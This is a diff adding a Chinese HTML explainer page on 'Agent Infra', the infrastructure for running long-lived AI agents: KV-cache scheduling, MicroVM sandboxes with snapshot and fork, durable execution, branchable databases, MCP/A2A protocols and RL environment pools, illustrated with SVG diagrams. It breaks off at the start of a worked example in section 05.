@@ -1,0 +1,687 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-theme="auto">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Agent Infra（智能体基础设施） · 知识拾遗</title>
+<meta name="description" content="传统云基建假设请求短且无状态，而智能体长周期、常停顿、爱分叉——整套底座都得重做。">
+<style>
+/* ============ 设计令牌 ============ */
+:root{
+  --bg:#fbfaf8; --bg-soft:#ffffff; --bg-sunk:#f2f0ec;
+  --fg:#1c1b19; --fg-soft:#57534e; --fg-dim:#8b857e;
+  --line:#e3e0da; --line-soft:#eeece7;
+  --accent:#2f5fd0; --accent-soft:#e8eefc;
+  --ok:#1c7c54; --ok-soft:#e3f3ec;
+  --warn:#a4661a; --warn-soft:#fbf0dd;
+  --key:#8a3ea8; --key-soft:#f5e9fa;
+  /* 图示配色（浅底） */
+  --d1:#2f5fd0; --d1-fill:#dfe8fb;
+  --d2:#1c7c54; --d2-fill:#dcefe6;
+  --d3:#a4661a; --d3-fill:#f8ecd8;
+  --d4:#8a3ea8; --d4-fill:#f1e4f7;
+  --d5:#5b6470; --d5-fill:#e7e9ec;
+  --shadow:0 1px 2px rgba(20,18,15,.05), 0 8px 24px rgba(20,18,15,.05);
+  --radius:14px;
+  --maxw:820px;
+}
+@media (prefers-color-scheme: dark){
+  :root:not([data-theme="light"]){
+    --bg:#14151a; --bg-soft:#1b1d23; --bg-sunk:#101115;
+    --fg:#e9e7e3; --fg-soft:#b3b0aa; --fg-dim:#807d77;
+    --line:#2c2f37; --line-soft:#23262c;
+    --accent:#88aaff; --accent-soft:#1d2436;
+    --ok:#6fcfa0; --ok-soft:#152a22;
+    --warn:#e0a962; --warn-soft:#2d2417;
+    --key:#cd9bea; --key-soft:#26192d;
+    --d1:#88aaff; --d1-fill:#1e2740;
+    --d2:#6fcfa0; --d2-fill:#162a23;
+    --d3:#e0a962; --d3-fill:#2c2418;
+    --d4:#cd9bea; --d4-fill:#271a2e;
+    --d5:#98a0ac; --d5-fill:#222630;
+    --shadow:0 1px 2px rgba(0,0,0,.35), 0 8px 24px rgba(0,0,0,.30);
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#14151a; --bg-soft:#1b1d23; --bg-sunk:#101115;
+  --fg:#e9e7e3; --fg-soft:#b3b0aa; --fg-dim:#807d77;
+  --line:#2c2f37; --line-soft:#23262c;
+  --accent:#88aaff; --accent-soft:#1d2436;
+  --ok:#6fcfa0; --ok-soft:#152a22;
+  --warn:#e0a962; --warn-soft:#2d2417;
+  --key:#cd9bea; --key-soft:#26192d;
+  --d1:#88aaff; --d1-fill:#1e2740;
+  --d2:#6fcfa0; --d2-fill:#162a23;
+  --d3:#e0a962; --d3-fill:#2c2418;
+  --d4:#cd9bea; --d4-fill:#271a2e;
+  --d5:#98a0ac; --d5-fill:#222630;
+  --shadow:0 1px 2px rgba(0,0,0,.35), 0 8px 24px rgba(0,0,0,.30);
+}
+
+/* ============ 基础排版 ============ */
+*,*::before,*::after{box-sizing:border-box}
+html{-webkit-text-size-adjust:100%; scroll-behavior:smooth}
+@media (prefers-reduced-motion: reduce){ html{scroll-behavior:auto} }
+body{
+  margin:0; background:var(--bg); color:var(--fg);
+  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Hiragino Sans GB","Microsoft YaHei","Noto Sans CJK SC",sans-serif;
+  font-size:17px; line-height:1.85;
+  text-rendering:optimizeLegibility;
+}
+p{margin:0 0 1em}
+a{color:var(--accent); text-underline-offset:3px}
+code,kbd{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;font-size:.88em}
+:not(pre)>code{background:var(--bg-sunk);border:1px solid var(--line-soft);border-radius:5px;padding:.1em .38em}
+pre{background:var(--bg-sunk);border:1px solid var(--line);border-radius:10px;padding:14px 16px;overflow-x:auto;line-height:1.6}
+hr{border:0;border-top:1px solid var(--line);margin:2.5em 0}
+
+/* ============ 骨架 ============ */
+.wrap{max-width:var(--maxw); margin:0 auto; padding:0 20px 80px}
+header.top{padding:52px 0 22px; border-bottom:1px solid var(--line)}
+main{min-width:0}
+
+.kicker{display:flex;flex-wrap:wrap;align-items:center;gap:8px;font-size:13px;color:var(--fg-dim);margin-bottom:14px}
+.kicker .tag{background:var(--bg-sunk);border:1px solid var(--line);border-radius:999px;padding:2px 10px}
+h1{font-size:clamp(28px,4.4vw,40px); line-height:1.3; margin:0 0 14px; letter-spacing:-.01em}
+.oneliner{font-size:19px;line-height:1.7;color:var(--fg-soft);margin:0;max-width:64ch}
+
+/* ============ 章节导航 · 可拖动的阅读进度轨道 ============ */
+.rail{position:fixed; top:0; right:0; height:100vh; width:34px; z-index:20;
+      display:flex; align-items:center; pointer-events:none}
+.rail-inner{position:relative; width:100%; height:min(74vh,640px)}
+.rail-track{position:absolute; right:0; top:0; width:2px; height:100%;
+            background:var(--line); border-radius:2px; pointer-events:auto; cursor:pointer}
+.rail-track::before{content:""; position:absolute; right:-13px; top:-8px; width:28px; height:calc(100% + 16px)}
+.rail-fill{position:absolute; right:0; top:0; width:2px; height:0;
+           background:var(--accent); border-radius:2px}
+.rail-thumb{position:absolute; right:-4px; top:0; width:10px; height:10px; border-radius:50%;
+            background:var(--accent); box-shadow:0 0 0 3px var(--bg); transform:translateY(-50%);
+            cursor:grab; pointer-events:auto; touch-action:none}
+.rail-thumb:active{cursor:grabbing}
+.rail-thumb:focus-visible{outline:2px solid var(--accent); outline-offset:4px}
+.rail.dragging .rail-thumb{transform:translateY(-50%) scale(1.35)}
+
+.rail-item{position:absolute; right:-3px; transform:translateY(-50%);
+           display:flex; flex-direction:row-reverse; align-items:center; gap:10px;
+           text-decoration:none; pointer-events:auto; white-space:nowrap}
+.rail-item .dot{width:8px; height:8px; border-radius:50%; flex:none;
+                background:var(--bg); box-shadow:inset 0 0 0 2px var(--line);
+                transition:box-shadow .15s, background .15s}
+.rail-item .lbl{font-size:12.5px; line-height:1.5; color:var(--fg-dim);
+                opacity:0; transform:translateX(8px); transition:opacity .18s, transform .18s, color .15s;
+                background:var(--bg-soft); border:1px solid var(--line); border-radius:7px;
+                padding:3px 9px; box-shadow:var(--shadow)}
+.rail-item:hover .dot{box-shadow:inset 0 0 0 2px var(--fg-dim)}
+.rail-item.done .dot{box-shadow:inset 0 0 0 2px var(--accent)}
+.rail-item.active .dot{background:var(--accent); box-shadow:inset 0 0 0 2px var(--accent)}
+.rail-item.active .lbl{color:var(--accent); font-weight:600}
+.rail-item:hover .lbl, .rail-item:focus-visible .lbl,
+.rail.dragging .rail-item.active .lbl{opacity:1; transform:none}
+
+@media (min-width:1300px){
+  .rail{right:auto; left:calc(50% + var(--maxw)/2 + 32px); width:200px}
+  .rail-track{right:auto; left:0}
+  .rail-track::before{right:auto; left:-13px}
+  .rail-fill{right:auto; left:0}
+  .rail-thumb{right:auto; left:-4px}
+  .rail-item{right:auto; left:-3px; flex-direction:row}
+  .rail-item .lbl{opacity:1; transform:none; background:none; border:0; box-shadow:none; padding:0}
+  .rail-item:hover .lbl{color:var(--fg)}
+}
+
+/* ============ 分节 ============ */
+section{padding-top:44px; scroll-margin-top:24px}
+section > h2{
+  font-size:24px; line-height:1.4; margin:0 0 6px; letter-spacing:-.005em;
+  display:flex; align-items:baseline; gap:12px;
+}
+section > h2 .num{
+  flex:none; font-size:13px; font-variant-numeric:tabular-nums; color:var(--accent);
+  background:var(--accent-soft); border-radius:8px; padding:2px 9px; font-weight:600;
+}
+.sec-goal{margin:0 0 18px; color:var(--fg-dim); font-size:14.5px}
+h3{font-size:18px;margin:1.8em 0 .5em}
+ul,ol{padding-left:1.35em;margin:0 0 1em}
+li{margin:.3em 0}
+li::marker{color:var(--fg-dim)}
+
+/* ============ 卡片 / 提示块 ============ */
+.card{background:var(--bg-soft);border:1px solid var(--line);border-radius:var(--radius);
+      padding:20px 22px;box-shadow:var(--shadow);margin:18px 0}
+.card > :last-child{margin-bottom:0}
+.callout{border-radius:var(--radius);padding:16px 20px;margin:18px 0;border:1px solid;font-size:16px}
+.callout > :last-child{margin-bottom:0}
+.callout .lbl{display:block;font-size:12px;letter-spacing:.1em;font-weight:700;margin-bottom:6px;opacity:.95}
+.callout.tldr{background:var(--accent-soft);border-color:transparent;color:var(--fg)}
+.callout.tldr .lbl{color:var(--accent)}
+.callout.key {background:var(--key-soft); border-color:transparent}
+.callout.key .lbl{color:var(--key)}
+.callout.warn{background:var(--warn-soft);border-color:transparent}
+.callout.warn .lbl{color:var(--warn)}
+.callout.ok  {background:var(--ok-soft);  border-color:transparent}
+.callout.ok .lbl{color:var(--ok)}
+
+/* ============ 图示 ============ */
+figure{margin:24px 0;padding:0}
+figure svg{display:block;width:100%;height:auto;
+  background:var(--bg-soft);border:1px solid var(--line);border-radius:var(--radius)}
+figure svg text{font-family:inherit}
+figcaption{margin-top:10px;font-size:14px;color:var(--fg-dim);line-height:1.65;text-align:center}
+figcaption b{color:var(--fg-soft)}
+figure .fig-note{margin-top:6px;font-size:13px;color:var(--fg-dim);text-align:center}
+figure.narrow svg{max-width:min(100%,380px);margin-inline:auto}
+
+/* ============ 表格 ============ */
+.table-scroll{overflow-x:auto;margin:18px 0;border:1px solid var(--line);border-radius:var(--radius)}
+table{border-collapse:collapse;width:100%;font-size:15.5px;min-width:460px}
+th,td{padding:11px 14px;text-align:left;border-bottom:1px solid var(--line-soft);vertical-align:top}
+thead th{background:var(--bg-sunk);font-size:13.5px;letter-spacing:.02em;color:var(--fg-soft);white-space:nowrap}
+tbody tr:last-child td{border-bottom:0}
+
+/* ============ 自测 ============ */
+.quiz{border:1px solid var(--line);border-radius:12px;background:var(--bg-soft);margin:12px 0;overflow:hidden}
+.quiz summary{cursor:pointer;padding:13px 18px;font-weight:600;list-style:none;display:flex;gap:10px;align-items:flex-start}
+.quiz summary::-webkit-details-marker{display:none}
+.quiz summary::before{content:"?";flex:none;width:22px;height:22px;border-radius:6px;background:var(--accent-soft);
+  color:var(--accent);font-size:13px;display:grid;place-items:center;margin-top:3px}
+.quiz[open] summary{border-bottom:1px solid var(--line-soft)}
+.quiz .ans{padding:14px 18px 4px;color:var(--fg-soft)}
+.quiz .ans > :last-child{margin-bottom:1em}
+
+/* ============ 页脚 ============ */
+footer{margin-top:64px;padding-top:22px;border-top:1px solid var(--line);
+  font-size:14px;color:var(--fg-dim);display:flex;flex-wrap:wrap;gap:6px 18px;justify-content:space-between}
+footer a{color:var(--fg-soft)}
+
+.theme-btn{position:fixed;left:16px;bottom:16px;z-index:21;width:40px;height:40px;border-radius:50%;
+  border:1px solid var(--line);background:var(--bg-soft);color:var(--fg-soft);cursor:pointer;
+  box-shadow:var(--shadow);font-size:16px;line-height:1}
+.theme-btn:hover{color:var(--fg)}
+
+@media print{
+  .theme-btn,.rail{display:none}
+  .wrap{margin:0 auto;max-width:none}
+  body{background:#fff;font-size:12pt}
+  .quiz[open] .ans,.quiz .ans{display:block}
+  section{page-break-inside:avoid}
+}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <header class="top">
+    <div class="kicker">
+      <span class="tag">计算机科学</span>
+      <span class="tag">AI 智能体</span>
+      <span class="tag">系统架构</span>
+      <span>2026-12-01</span>
+    </div>
+    <h1>Agent Infra（智能体基础设施）</h1>
+    <p class="oneliner">传统云基建假设请求短且无状态，而智能体长周期、常停顿、爱分叉——整套底座都得重做。</p>
+  </header>
+
+  <main>
+
+    <!-- ① 一句话概括 -->
+    <section id="s1">
+      <h2><span class="num">01</span>一句话讲清</h2>
+      <p class="sec-goal">目标：30 秒建立最粗的正确认知。</p>
+      <div class="callout tldr">
+        <span class="lbl">TL;DR</span>
+        <p>把智能体真正放到生产环境跑起来，光有模型和外围的提示词、检查脚本（harness）还不够，底下还得有一整套管算力调度、代码隔离、断点续跑和状态回滚的底层系统——这就是 Agent Infra。传统的云服务器和数据库是为“人点一下按钮、一秒内返回结果”设计的；而智能体一跑就是几十分钟、中途频繁停下来等工具或等人、还会同时试几条路再回滚，旧底座一接就会丢进度、烧冤枉钱，甚至被生成的代码搞穿宿主机。</p>
+      </div>
+      <ul>
+        <li><b>是什么</b>：专门承接智能体负载的底层系统层，涵盖有状态推理调度、微沙箱运行时、持久化编排、可分叉存储与记忆、通信协议及强化学习环境池。</li>
+        <li><b>解决什么</b>：消除“长周期、走走停停、带破坏性副作用的智能体程序”与“无状态短请求 Web 基建”之间的错配——停顿时不白占算力，崩溃后能从断点接着跑，试错搞砸了能秒级回滚。</li>
+        <li><b>代价是什么</b>：状态管理复杂度陡增（多级缓存驻留、快照存储、工作流重放与外部接口幂等冲突），单轮问答或固定三步短流水线完全犯不上动用这套重装备。</li>
+      </ul>
+    </section>
+
+    <!-- ② 从问题出发 -->
+    <section id="s2">
+      <h2><span class="num">02</span>为什么会有它</h2>
+      <p class="sec-goal">目标：先感受到旧云底座接上智能体时的三处爆雷，概念才有落点。</p>
+      <p>假设你上线了一个自动修线上 Bug 的编码智能体。一次常规任务要跑 30 轮：先读 4 万 token 的代码库，调模型思考 2 秒，去终端跑全量测试等 90 秒，试着改一版数据库迁移脚本，最后发请求等值班工程师点“批准合并”——这一等就是 6 小时。</p>
+      <p>如果你直接把它架在传统 Web 云底座（默认配置的推理服务 + 普通容器 + 多租户共享数据库）上，三颗雷会挨个炸响：</p>
+      <ol>
+        <li><b>等工具的 90 秒里，显存缓存被清空了</b>：传统推理引擎以为这一轮请求已经“结束”，按最近最少使用（LRU）策略把那 4 万 token 的键值缓存（KV cache）踢出显存。测试跑完回来，第 9 轮把前情提要从头重算一遍，首字延迟和算力账单双双翻倍。</li>
+        <li><b>试错改库时，把隔壁会话污染了</b>：智能体生成了一条有瑕疵的迁移语句，直接改坏了共享测试库的表结构，顺带让同一时刻跑在库上的另外三个智能体集体报错。</li>
+        <li><b>等审批的 6 小时里，进程重启导致前功尽弃</b>：Kubernetes 一次常规节点缩容杀掉了容器，内存里的循环变量全部蒸发。工程师点下“批准”时，前 28 轮烧掉的几美元 token 和跑通的补丁当场清零，只能从第 1 轮重头再来。</li>
+      </ol>
+      <figure>
+        <svg viewBox="0 0 720 310" role="img" aria-label="左右对比：左侧传统 Web 请求短促无状态且安全，右侧编码智能体跨小时运行并在等工具、改数据库、等人工审批三处爆雷">
+          <defs>
+            <marker id="arrow1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+              <path d="M0,0 L10,5 L0,10 z" fill="var(--d5)"/>
+            </marker>
+          </defs>
+          <g stroke-width="1.5">
+            <rect x="22" y="20" width="256" height="248" rx="10" fill="var(--bg-sunk)" stroke="var(--line)"/>
+            <line x1="296" y1="20" x2="296" y2="268" stroke="var(--line)" stroke-dasharray="5 5"/>
+            <rect x="314" y="20" width="384" height="248" rx="10" fill="var(--bg-sunk)" stroke="var(--line)"/>
+
+            <!-- 左侧：短请求条 -->
+            <rect x="44" y="72" width="90" height="28" rx="6" fill="var(--d2-fill)" stroke="var(--d2)"/>
+            <line x1="138" y1="86" x2="188" y2="86" stroke="var(--d5)" marker-end="url(#arrow1)"/>
+            <rect x="194" y="72" width="64" height="28" rx="6" fill="var(--d5-fill)" stroke="var(--d5)"/>
+
+            <!-- 右侧：智能体长会话三处爆雷 -->
+            <rect x="334" y="68" width="344" height="52" rx="8" fill="var(--d3-fill)" stroke="var(--d3)"/>
+            <rect x="334" y="132" width="344" height="52" rx="8" fill="var(--d3-fill)" stroke="var(--d3)"/>
+            <rect x="334" y="196" width="344" height="52" rx="8" fill="var(--d3-fill)" stroke="var(--d3)"/>
+          </g>
+
+          <g font-size="15" font-weight="600" fill="var(--fg)">
+            <text x="150" y="48" text-anchor="middle">传统云假设的 Web 请求</text>
+            <text x="506" y="48" text-anchor="middle">编码智能体的真实会话（30 轮 / 6h）</text>
+          </g>
+
+          <g font-size="13" fill="var(--fg)" text-anchor="middle" dominant-baseline="middle">
+            <text x="89" y="86">HTTP 200ms</text>
+            <text x="226" y="86">即焚</text>
+          </g>
+          <g font-size="13.5" fill="var(--fg-soft)">
+            <text x="44" y="136">✓ 毫秒级跑完，挂了整条重试即可</text>
+            <text x="44" y="172">✓ 内存无状态，任意节点可承接</text>
+            <text x="44" y="208">✓ 跑的是你审过的确定性业务代码</text>
+          </g>
+
+          <g font-size="13.5" font-weight="600" fill="var(--d3)">
+            <text x="350" y="89">① 跑单测停顿 90 秒 → 显存缓存被驱逐</text>
+            <text x="350" y="153">② 试错跑迁移脚本 → 写坏共享测试库</text>
+            <text x="350" y="217">③ 等人工审批 6 小时 → Pod 重启进度清零</text>
+          </g>
+          <g font-size="12.5" fill="var(--fg-soft)">
+            <text x="350" y="109">4 万 token 上下文在下一轮被迫从头重算 Prefill</text>
+            <text x="350" y="173">不可信动作缺乏独立分支与内核级隔离边界</text>
+            <text x="350" y="237">内存态循环扛不住节点缩容，前 28 轮算力白烧</text>
+          </g>
+
+          <text x="360" y="292" font-size="13" fill="var(--fg-dim)" text-anchor="middle">负载从“阅后即焚的短请求”变成“长周期有副作用的程序”，旧底座的三个前提同时失守</text>
+        </svg>
+        <figcaption><b>图 1 · </b>把走走停停、带副作用的长会话硬塞进“阅后即焚”的短请求底座，三处断裂是必然的。</figcaption>
+      </figure>
+      <p>问题不出在模型不够聪明，也不出在提示词没写好，而是<b>底下那套基础设施对“什么叫一次请求”的基本假设全错了</b>。</p>
+    </section>
+
+    <!-- ③ 直觉类比 -->
+    <section id="s3">
+      <h2><span class="num">03</span>先建立直觉</h2>
+      <p class="sec-goal">目标：顺着已有的 Harness 视角往外退一步，看清工位与整栋实验楼的分工。</p>
+      <div class="callout key">
+        <span class="lbl">打个比方</span>
+        <p>如果说 <a href="../harness-engineering/index.html">Harness 工程</a> 是给单个新人配好一张<b>工位</b>（桌上的操作手册、提交前的自动检查器、受限的工牌），那么 <b>Agent Infra 就是整栋实验大楼的防爆隔间、水电网与物业调度系统</b>。而且这栋楼里住的不是朝九晚五的文员，而是几千个随时做危险化学实验、做一半突然定格发呆半天、还动不动把自己克隆成三份同时试不同配方的研究员。普通写字楼跳一次闸全楼重做；这栋实验楼必须做到：谁定格了就自动断电保鲜，谁炸了炉子绝不波及隔壁隔间，谁要试新配方一秒钟就能复印出一整套一模一样的烧杯。</p>
+        <p><b>这个比方在哪里会失效</b>：现实里大楼的供电局不需要偷看研究员的实验笔记，照样能稳定送电。但在 Agent Infra 里，<b>底层资源调度器被迫向上穿透，去理解上层程序跑到了哪一步</b>。如果显卡调度器不知道智能体此刻停下来是“去调一个 2 秒就回来的搜索接口”还是“彻底结束了对话”，它就无法判断那几 GB 的上下文缓存该留还是该删。传统系统严守的“应用逻辑与底层设施互不感知”，在这里失效了。</p>
+      </div>
+      <figure>
+        <svg viewBox="0 0 720 310" role="img" aria-label="三层嵌套结构：最内层是冻结的模型权重，中间层是管单次控制回路的 Harness，最外层是提供有状态调度、微沙箱、持久化重放与双协议底座的 Agent Infra">
+          <g stroke-width="1.5">
+            <!-- 外层 Agent Infra -->
+            <rect x="26" y="18" width="668" height="252" rx="14" fill="var(--d1-fill)" stroke="var(--d1)"/>
+            <!-- 中层 Harness -->
+            <rect x="92" y="68" width="536" height="136" rx="11" fill="var(--d2-fill)" stroke="var(--d2)"/>
+            <!-- 内层 Model -->
+            <rect x="246" y="106" width="228" height="76" rx="9" fill="var(--d4-fill)" stroke="var(--d4)"/>
+
+            <!-- 外层底部四个原语药丸 -->
+            <rect x="46"  y="220" width="150" height="34" rx="7" fill="var(--bg-soft)" stroke="var(--d1)"/>
+            <rect x="206" y="220" width="150" height="34" rx="7" fill="var(--bg-soft)" stroke="var(--d1)"/>
+            <rect x="366" y="220" width="150" height="34" rx="7" fill="var(--bg-soft)" stroke="var(--d1)"/>
+            <rect x="526" y="220" width="148" height="34" rx="7" fill="var(--bg-soft)" stroke="var(--d1)"/>
+          </g>
+
+          <text x="48" y="46" font-size="15.5" font-weight="700" fill="var(--d1)">Agent Infra · 多租户系统原语底座（管隔离、存活、分叉与吞吐）</text>
+          <text x="112" y="93" font-size="14.5" font-weight="600" fill="var(--d2)">Harness · 单工位控制回路（管单次任务怎么少犯错）</text>
+
+          <g font-size="13" fill="var(--fg-soft)" text-anchor="middle">
+            <text x="168" y="140">前馈 Guides</text>
+            <text x="168" y="160">规范 · 模板 · 脚手架</text>
+            <text x="552" y="140">反馈 Sensors</text>
+            <text x="552" y="160">Linter · 单测 · 退出码</text>
+          </g>
+
+          <g text-anchor="middle">
+            <text x="360" y="138" font-size="15.5" font-weight="700" fill="var(--d4)">Model · 模型权重</text>
+            <text x="360" y="162" font-size="12.5" fill="var(--fg-soft)">单步推理生成（推理时冻结）</text>
+          </g>
+
+          <g font-size="12.5" font-weight="600" fill="var(--fg)" text-anchor="middle" dominant-baseline="middle">
+            <text x="121" y="237">程序感知 KV 调度</text>
+            <text x="281" y="237">MicroVM 快照分叉</text>
+            <text x="441" y="237">持久化执行重放</text>
+            <text x="600" y="237">MCP/A2A · 环境池</text>
+          </g>
+
+          <text x="360" y="292" font-size="13" fill="var(--fg-dim)" text-anchor="middle">越往里越关乎单步智力，越往外越关乎上千个会话并发时的故障半径与单位成本</text>
+        </svg>
+        <figcaption><b>图 2 · </b>Harness 围着单个模型修控制回路；Agent Infra 在更外圈托住成千上万个回路的状态、隔离与容错。</figcaption>
+      </figure>
+    </section>
+
+    <!-- ④ 核心机制 -->
+    <section id="s4">
+      <h2><span class="num">04</span>它到底怎么运作</h2>
+      <p class="sec-goal">目标：拆开 2025–2026 年收敛出的六层系统原语，看每一层替应用代码接管了什么。</p>
+      <h3>准确定义</h3>
+      <p><b>Agent Infra（智能体基础设施）</b>是介于底层算力/存储硬件与上层智能体应用（模型 + harness）之间的系统软件栈。它的核心动作只有一件：<b>把原本由应用开发者在业务代码里手搓的“跨轮状态驻留、不可信代码隔离、崩溃断点恢复、数据分叉回滚与跨体通信”，下沉为确定性的系统原语（system primitives）</b>。</p>
+
+      <h3>拆成六层看</h3>
+      <ol>
+        <li><b>程序感知推理调度（Program-aware Serving）</b>：不再把每次模型调用当成孤立请求。UC Berkeley 等提出的 <b>Autellix / Agentix</b> 把整个智能体运行建模为动态有向无环图（DAG），按程序累计服务时长调度以消除队头阻塞（head-of-line blocking），在同等延迟下将程序吞吐提升 4–15 倍；<b>Continuum</b> 则针对工具调用停顿引入键值缓存生存时间（KV cache TTL），根据重算代价与预期等待时长动态决定显存驻留，在 SWE-bench 等多轮负载上将平均作业完成时间缩短 8 倍以上；工业界还通过 <b>LMCache</b>、<b>Mooncake</b> 将长上下文 KV 分层卸载至 CPU 内存与 NVMe。</li>
+        <li><b>可快照微沙箱（Snapshotable Sandboxes）</b>：智能体需要执行任意 Bash、编译代码和操控无头浏览器（如 <b>Browserbase + Stagehand</b>）。底层运行时从共享内核的普通容器转向硬件虚拟化的 <b>Firecracker MicroVM</b>（如 <b>E2B</b>）或拦截系统调用的用户态内核 <b>gVisor</b>（如 <b>Modal</b>），并补齐两个核心原语：<code>pause/resume</code>（等待思考或人工时把内存页与磁盘冻结落盘，零空闲算力开销）与 <code>fork</code>（写时复制克隆平行沙箱试跑多套方案）。同时敏感密钥留在沙箱外的身份代理网关动态签名。</li>
+        <li><b>持久化执行编排（Durable Execution）</b>：为跨分钟、跨天任务兜底。以 <b>Temporal</b>、<b>Restate</b> 为代表的事件溯源重放（event sourcing replay）引擎，以及以 <b>DBOS</b> 为代表的数据库事务检查点（transactional checkpointing）框架，会在每步模型或工具调用完成时落盘记录；一旦进程崩溃重启，新进程重放历史日志，直接跳过已完成步骤并注入缓存输出，挂起等人工审批数天也不占用活跃计算进程。</li>
+        <li><b>可分叉存储与专用记忆（Branchable State &amp; Memory）</b>：淘汰所有会话挤一张共享业务大表的模式，转向 <b>Database-per-Agent</b>（如基于 SQLite 的 <b>Turso / AgentFS</b>，把完整文件树、KV 状态与工具审计轨迹装进单文件，拷贝即快照）或基于写时复制（Copy-on-Write）的毫秒级数据库分支（如 <b>Neon</b> Serverless Postgres）。长期记忆层则分化为三条路线：仿操作系统虚拟内存换页的自编辑记忆（<b>Letta</b>）、给每条事实加有效时间窗 <code>[t_valid, t_invalid]</code> 的时序知识图谱（<b>Zep / Graphiti</b>），以及旁路自动抽取事实的混合存储（<b>Mem0</b>）。</li>
+        <li><b>双层互操作协议与语义可观测（Protocols &amp; Semantic Telemetry）</b>：Linux 基金会旗下的 Agentic AI Foundation（AAIF）确立了纵横双协议格局——纵向用 <b>MCP（Model Context Protocol）</b> 统一智能体挂载外部工具与资源的接口；横向用 <b>A2A（Agent2Agent）</b> 让跨框架、跨厂商的智能体通过 <code>Agent Card</code> 发现彼此能力并委派任务。可观测层依托 <b>OpenTelemetry</b> 语义约定，把“模型推理 → MCP 调工具 → A2A 跨体移交 → Token 成本”串成同一棵分布式追踪树。</li>
+        <li><b>全异步强化学习环境池（Async Agentic RL Infra）</b>：后训练阶段需要在真实代码库或浏览器中并发跑数万条长尾轨迹（rollout）。单条轨迹可能卡在跑测试上长达数分钟（CPU/IO 密集），同步等待会让训练显卡大面积空转。<b>verl</b>、<b>AReaL</b>、<b>SkyRL</b> 与 <b>Prime Sandboxes</b> 等将“环境交互采样”与“GPU 梯度更新”彻底异步解耦，配合毫秒级重置的微虚拟机池喂饱训练集群。</li>
+      </ol>
+
+      <figure>
+        <svg viewBox="0 0 720 350" role="img" aria-label="坐标谱系图：横轴为启动与恢复开销从快到慢，纵轴为内核隔离强度从弱到强，展示内存快照如何将微虚拟机从右上角的秒级冷启动拉回左上角百毫秒级恢复">
+          <defs>
+            <marker id="arrow2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+              <path d="M0,0 L10,5 L0,10 z" fill="var(--d1)"/>
+            </marker>
+          </defs>
+          <g stroke-width="1.5">
+            <!-- 坐标轴 -->
+            <line x1="96" y1="296" x2="688" y2="296" stroke="var(--line)"/>
+            <line x1="96" y1="296" x2="96"  y2="34"  stroke="var(--line)"/>
+            <!-- 传统权衡斜坡 -->
+            <line x1="138" y1="268" x2="604" y2="76" stroke="var(--d5)" stroke-dasharray="6 6"/>
+
+            <!-- 斜坡节点 -->
+            <circle cx="148" cy="264" r="8" fill="var(--d5-fill)" stroke="var(--d5)"/>
+            <circle cx="262" cy="217" r="8" fill="var(--d4-fill)" stroke="var(--d4)"/>
+            <circle cx="386" cy="166" r="8" fill="var(--d5-fill)" stroke="var(--d5)"/>
+            <circle cx="496" cy="120" r="8" fill="var(--d2-fill)" stroke="var(--d2)"/>
+            <circle cx="604" cy="76"  r="8" fill="var(--d3-fill)" stroke="var(--d3)"/>
+
+            <!-- 快照跃迁箭头与目标框 -->
+            <path d="M590,72 Q460,36 336,68" fill="none" stroke="var(--d1)" stroke-dasharray="5 4" marker-end="url(#arrow2)"/>
+            <rect x="122" y="48" width="206" height="58" rx="9" fill="var(--d1-fill)" stroke="var(--d1)"/>
+          </g>
+
+          <!-- 节点标签 -->
+          <g font-size="13.5" font-weight="600" fill="var(--fg)">
+            <text x="164" y="268">裸进程</text>
+            <text x="278" y="214">V8 Isolate（Cloudflare）</text>
+            <text x="402" y="164">普通容器（Docker）</text>
+            <text x="512" y="118">gVisor（Modal）</text>
+            <text x="520" y="98" fill="var(--d3)">传统完整 VM</text>
+          </g>
+          <g font-size="12" fill="var(--fg-soft)">
+            <text x="164" y="285">无隔离 · 极易误伤宿主</text>
+            <text x="278" y="232">毫秒冷启 · 仅限 JS/Wasm</text>
+            <text x="402" y="182">共享宿主机内核</text>
+            <text x="512" y="136">用户态内核拦截系统调用</text>
+          </g>
+
+          <!-- 左上角快照微虚拟机 -->
+          <text x="225" y="72" font-size="13.5" font-weight="700" fill="var(--d1)" text-anchor="middle">MicroVM + 快照（E2B 等）</text>
+          <text x="225" y="92" font-size="12" fill="var(--fg-soft)" text-anchor="middle">独立内核 + 百毫秒 Resume/Fork</text>
+          <text x="466" y="46" font-size="12.5" font-weight="600" fill="var(--d1)" text-anchor="middle">内存快照跳过冷启动</text>
+
+          <!-- 轴说明 -->
+          <g font-size="13" fill="var(--fg-dim)">
+            <text x="106" y="30">↑ 内核与故障隔离强度（弱 → 硬件级）</text>
+            <text x="686" y="322" text-anchor="end">启动与状态切换耗时（毫秒 → 秒级） →</text>
+          </g>
+        </svg>
+        <figcaption><b>图 3 · </b>内存快照把微虚拟机从右上角的“重而慢”拉回百毫秒级恢复，兼顾了硬件隔离与多步试错速度。</figcaption>
+      </figure>
+    </section>
+
+    <!-- ⑤ 具体例子 -->
+    <section id="s5">
+      <h2><span class="num">05</span>走一个具体例子</h2>
+      <p class="sec-goal">目标：把 02 节炸雷的那次 30 轮修 Bug 会话放到新底座上重跑一遍，对照每一步的数字变化。</p>
+      <p>回到 02 节那个跑 30 轮修线上 Bug 的编码智能体。现在把底下换成现代 Agent Infra 组合（<code>Temporal 持久化编排 + KV Cache TTL 推理层 + E2B MicroVM 沙箱 + AgentFS / CoW 数据库分支</code>），看同样的三次意外发生时，系统内部怎么接招：</p>
+
+      <figure>
